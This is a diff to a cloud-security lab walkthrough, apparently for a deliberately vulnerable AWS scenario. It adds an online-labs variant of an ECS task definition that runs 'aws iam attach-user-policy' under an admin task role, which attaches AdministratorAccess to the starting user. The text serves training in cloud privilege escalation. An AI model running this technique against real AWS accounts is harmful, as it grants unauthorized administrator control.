@@ -72,6 +72,11 @@ Save that subnet ID — you will need it when launching the task.
 
 Register a task definition that uses the admin role as both the task role and the execution role, and specifies an AWS CLI command to attach `AdministratorAccess` to yourself:
 
+> [!ONLINE]
+> **Online labs:** Containers in the online labs environment have no outbound internet access, so the public image in this step will not pull. Substitute the Lab Image value shown in your lab terminal (export it as `LAB_IMAGE`) for `public.ecr.aws/aws-cli/aws-cli:latest` -- it already includes the AWS CLI.
+
+**Self-hosted (default):**
+
 ```bash
 aws ecs register-task-definition \
   --family pl-prod-ecs-004-privesc \
@@ -81,6 +86,21 @@ aws ecs register-task-definition \
   --requires-compatibilities FARGATE \
   --cpu 256 --memory 512 \
   --container-definitions '[{"name":"privesc","image":"public.ecr.aws/aws-cli/aws-cli:latest","command":["iam","attach-user-policy","--user-name","pl-prod-ecs-004-to-admin-starting-user","--policy-arn","arn:aws:iam::aws:policy/AdministratorAccess"]}]'
+```
+
+**Online labs:**
+
+```bash
+LAB_IMAGE="<the Lab Image value shown in your lab terminal>"
+# ($LAB_IMAGE is spliced into the single-quoted JSON with the '"…"' idiom)
+aws ecs register-task-definition \
+  --family pl-prod-ecs-004-privesc \
+  --task-role-arn arn:aws:iam::${ACCOUNT_ID}:role/pl-prod-ecs-004-to-admin-target-role \
+  --execution-role-arn arn:aws:iam::${ACCOUNT_ID}:role/pl-prod-ecs-004-to-admin-target-role \
+  --network-mode awsvpc \
+  --requires-compatibilities FARGATE \
+  --cpu 256 --memory 512 \
+  --container-definitions '[{"name":"privesc","image":"'"$LAB_IMAGE"'","command":["iam","attach-user-policy","--user-name","pl-prod-ecs-004-to-admin-starting-user","--policy-arn","arn:aws:iam::aws:policy/AdministratorAccess"]}]'
 ```
 
 The `--task-role-arn` is what matters for the privilege escalation: the running container receives temporary credentials for that role via the ECS task metadata endpoint. Because you specified `iam:AttachUserPolicy` as the container command, the task will use those admin credentials to attach `AdministratorAccess` to your starting user the moment it starts.
@@ -108,11 +128,6 @@ aws ecs describe-tasks \
 
 Wait for the task to reach `STOPPED` status with an exit code of `0` on the container.
 
-### Online Labs vs. Self-Hosted
-
-**Self-hosted (default):** the walkthrough above works exactly as written -- the Fargate task or Batch job pulls its container image straight from the public registry.
-
-**Online labs:** in the online labs environment, containers have no outbound internet access, so public registries such as Docker Hub are unreachable and the image pull fails. Use the pre-built private ECR image that ships with the online lab environment instead -- it already has the AWS CLI installed, so drop any `apk add` / `pip install` bootstrapping from the container command and run the same AWS CLI command directly.
 
 ## Verification
 
